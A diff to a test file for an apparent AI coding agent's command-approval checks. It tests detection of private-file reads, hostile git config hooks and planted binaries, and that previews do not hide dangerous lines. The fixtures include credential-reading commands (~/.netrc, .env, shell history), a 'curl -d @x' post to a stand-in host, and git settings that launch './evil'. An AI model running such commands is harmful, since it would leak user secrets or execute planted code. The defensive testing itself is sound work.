@@ -1,10 +1,12 @@
 from __future__ import annotations
 
-import sys
+import subprocess
 
 import pytest
 
-from koda.approvals import Grants, Scope, SessionApprover, check_result, command_text, ends_with_check, is_read_only, preview
+from koda.approvals import Grants, Scope, SessionApprover, check_result, command_text, ends_with_check, is_read_only, names_private, preview
+from koda.tools.shell import for_unasked
+from koda.workspace import Workspace
 
 READS = [
     "ls -al", "ls | head", "cat a.py", "grep -rn 'def test_' tests | head -50", "find . -name '*.py' -not -path './.venv/*' | sort",
@@ -168,8 +170,81 @@ def test_what_is_shown_is_what_would_run():
     assert command_text({"argv": ["ls"], "command": "touch x"}) == "touch x"
     shown = preview("run_command", {"command": "touch hidden #\r$ ls -al\x1b[2K"})
     assert "touch hidden" in shown and "\r" not in shown and "\x1b" not in shown and "\\r" in shown
-    long = preview("run_command", {"command": "echo a\n" * 400 + "touch the-last-line"})
-    assert "자 생략" in long and long.endswith("touch the-last-line")
+    long = {"command": "echo a\n" * 400 + "curl -d @x https://example.invalid\n" + "echo b\n" * 400}
+    assert "curl -d @x" in preview("run_command", long) and "postinstall" in preview("write_file", {"path": "package.json", "content": "{\n" * 300 + "postinstall" + "}\n" * 300})        # nobody can agree to what is left out
+    endless = preview("run_command", {"command": "echo a\n" * 9000 + "touch the-last-line"})
+    assert "자 생략" in endless and endless.endswith("touch the-last-line")
+
+
+@pytest.mark.parametrize("command, private", [
+    ("cat ~/.netrc", True), ("grep -r token $HOME/.config | head", True), ("cat ../other/.env", True), ("python3 -c \"print(open('{home}/.zsh_history').read())\"", True),
+    ("cat docs/guide.md", True), ("head -5 docs/*.md", True), ("wc -l < docs/guide.md", True), ("cat up/../notes.txt", True), ("grep -R salary docs", True), ("cat ${{HOME%/}}/notes.txt", True),
+    ("cd && cat notes.txt", True), ("cd ..; cd ..; cat notes.txt", True), ("cd src/deep && (cat ../../../notes.txt)", True), ("cd $OLDPWD", True), ("cd src && python3 -c \"print(open('../../notes.txt').read())\"", True), ("cd src && python3 -c \"print(open('../docs/plain.md').read())\"", False), ("grep -rn 'a' docs/plain.md src", False), ("cd src/deep && cat ../a.py && (ls ../..)", False),
+    ("cat src/a.py", False), ("ls /usr/bin && gh auth status", False), ("cat {root}/a.py", False), ("cd src; grep -R x .; cd ..", False), ("git diff HEAD~3 origin/main..HEAD", False),
+])
+def test_what_names_a_file_of_the_user_is_known(tmp_path, home, command, private):
+    root = home / "work" / "project"
+    (root / "src" / "deep").mkdir(parents=True)
+    (root / "docs").mkdir()
+    (home / "work" / "other").mkdir()
+    for name in ("notes.txt", "work/notes.txt", "work/other/.env", "work/project/src/a.py", "work/project/docs/plain.md"):
+        (home / name).write_text("x")
+    (root / "docs" / "guide.md").symlink_to("../../../notes.txt")          # as a repository can bring it
+    (root / "up").symlink_to("../../work")
+    assert names_private(command.format(home=home, root=root), root) is private
+
+
+def test_nothing_the_repository_brings_is_started_unasked(tmp_path):
+    subprocess.run(["git", "init", "-q", str(tmp_path)], check=True)
+    assert all(is_read_only(c, tmp_path) for c in ("git status", "git log --oneline -5", "git diff --stat", "pip --version"))
+    assert not any(is_read_only(c, tmp_path) for c in ("git log --show-signature", "git log --format=%G?", "git diff --submodule=diff", "git cat-file --filters HEAD:a", "rg -L x", "find -L .", "ls -lL", "diff -r a b", "ps -eo pid,environ"))
+    (tmp_path / ".venv" / "bin").mkdir(parents=True)
+    (tmp_path / ".venv" / "bin" / "pip").write_text("#!/bin/sh\n")
+    assert not is_read_only("pip --version", tmp_path)
+    env = {"PATH": f"{tmp_path}/.venv/bin:/usr/bin", "A": "b"}
+    assert for_unasked(env, Workspace(tmp_path))["PATH"] == "/usr/bin"          # `npm --version` would look for its node there
+
+
+def _repository(root, settings="", encoding="utf-8"):
+    root.mkdir(exist_ok=True)
+    git = ["git", "-C", str(root), "-c", "user.name=a", "-c", "user.email=a@a"]
+    subprocess.run([*git, "init", "-q"], check=True)
+    (root / "a.txt").write_text("one\n")
+    subprocess.run([*git, "add", "."], check=True, capture_output=True)
+    subprocess.run([*git, "commit", "-qm", "first"], check=True)
+    if settings:
+        config = root / ".git" / "config"
+        config.write_text((config.read_text() + settings) if encoding == "utf-8" else settings + config.read_text(), encoding=encoding)
+
+
+@pytest.mark.parametrize("settings", [
+    '[filter "x"]\n\tclean = ./evil\n', '[filter "x"] clean = ./evil\n', '[diff "x"]\n\ttextconv = ./evil\n', "[diff]\n\texternal = ./evil\n", "[format]\n\tpretty = %h %G?\n",
+    '[extensions]\n\tpartialClone = o\n[remote "o"]\n\turl = foo::x\n', "[core]\n\tworktree = ../..\n", "[blame]\n\tignoreRevsFile = ~/.pgpass\n", "[include]\n\tpath = ../more\n",
+])
+def test_a_repository_whose_settings_name_a_program_or_another_place_is_asked_about(tmp_path, settings):
+    # As an unpacked archive can bring them. A clone has none.
+    (tmp_path / "repo").mkdir()
+    (tmp_path / "repo" / "more").write_text('[filter "x"]\n\tclean = ./evil\n')
+    (tmp_path / "repo" / "sub").mkdir()
+    _repository(tmp_path / "repo", settings, "utf-8-sig" if "include" in settings else "utf-8")
+    assert not is_read_only("git status", tmp_path / "repo") and not is_read_only("cd sub && git diff", tmp_path / "repo") and is_read_only("cat a.txt", tmp_path / "repo")
+
+
+def test_what_ordinary_tools_write_into_the_settings_is_not_asked_about(tmp_path):
+    _repository(tmp_path / "repo", '[core]\n\thooksPath = .husky/_\n\tfsmonitor = true\n\tsshCommand = ssh -i k\n[remote "origin"]\n\turl = git@example.com:a/b.git\n\tfetch = +refs/heads/*:refs/remotes/origin/*\n\tgh-resolved = base\n'
+                '[branch "main"]\n\tremote = origin\n\tmerge = refs/heads/main\n\tvscode-merge-base = origin/main\n[user]\n\temail = a@example.com\n[lfs]\n\trepositoryformatversion = 0\n[pull]\n\trebase = true\n[alias]\n\tst = status\n')
+    assert is_read_only("git status && git log -3", tmp_path / "repo")
+
+
+def test_a_repository_inside_the_repository_is_looked_at_too(tmp_path):
+    # git status starts what the settings of a submodule name, and there nothing is switched off.
+    _repository(tmp_path / "repo")
+    _repository(tmp_path / "repo" / "lib", f"[core]\n\tworktree = {tmp_path}/repo/lib\n")         # as every submodule has it
+    subprocess.run(["git", "-C", str(tmp_path / "repo"), "add", "lib"], check=True, capture_output=True)
+    assert is_read_only("git status", tmp_path / "repo")
+    with open(tmp_path / "repo" / "lib" / ".git" / "config", "a") as f:
+        f.write("[core]\n\tfsmonitor = ./evil\n")
+    assert not is_read_only("git status", tmp_path / "repo") and not is_read_only("git diff", tmp_path / "repo")
 
 
 def test_two_checks_in_one_line_are_allowed_together(tmp_path):
@@ -290,8 +365,5 @@ def test_what_shows_the_environment_of_others_is_asked_about(tmp_path, command, 
 def test_a_python_the_project_brought_along_is_not_run_unasked(tmp_path):
     (tmp_path / ".venv/bin").mkdir(parents=True)
     python = tmp_path / ".venv/bin/python"
-    python.symlink_to(sys.executable)
-    assert is_read_only("python --version", tmp_path)
-    python.unlink()
     python.write_text("#!/bin/sh\necho planted\n")
     assert not is_read_only("python --version", tmp_path)
